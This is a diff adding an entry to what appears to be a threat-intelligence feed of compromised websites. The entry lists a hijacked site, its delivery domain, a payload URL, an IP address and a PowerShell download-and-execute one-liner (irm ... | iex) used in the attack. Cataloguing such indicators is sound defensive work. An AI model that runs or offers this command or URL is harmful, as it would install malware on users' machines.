@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "www.belloverde.it",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/nFYFCWit2w1zXKc-=345fb593a3d347ed"
+    ],
+    "IP": [
+      "89.46.110.43"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/nFYFCWit2w1zXKc-=345fb593a3d347ed' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/nFYFCWit2w1zXKc-=345fb593a3d347ed"
+    ],
+    "ReportId": "cmx2ksq9l0lyz0omlpbjn3lsf",
+    "ScannedAt": "2026-11-30T01:14:52.063000+00:00"
+  },
+  {
     "UrlDomain": "www.svdetectiveagency.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
